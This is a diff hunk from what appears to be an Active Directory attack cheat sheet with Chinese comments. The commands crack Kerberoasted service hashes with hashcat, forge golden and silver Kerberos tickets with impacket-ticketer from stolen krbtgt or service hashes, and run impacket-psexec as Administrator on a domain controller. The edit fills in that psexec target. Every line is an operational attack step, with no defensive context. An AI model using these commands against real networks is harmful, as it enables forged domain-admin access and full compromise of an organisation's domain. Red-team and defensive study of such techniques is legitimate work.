@@ -16,7 +16,7 @@ hashcat -m 13100 spn.hashes wordlist.txt
 # 黄金票据（需要 krbtgt Hash，T1558.001）
 impacket-ticketer -nthash KRBTGT_HASH -domain-sid S-1-5-21-xxx -domain corp.local Administrator
 export KRB5CCNAME=Administrator.ccache
-impacket-psexec -k -no-pass corp.local/<EMAIL-REDACTED>
+impacket-psexec -k -no-pass corp.local/Administrator@dc.corp.local
 
 # 白银票据（需要目标服务 Hash，T1558.002）
 impacket-ticketer -nthash SERVICE_HASH -domain-sid S-1-5-21-xxx -domain corp.local -spn cifs/dc.corp.local user
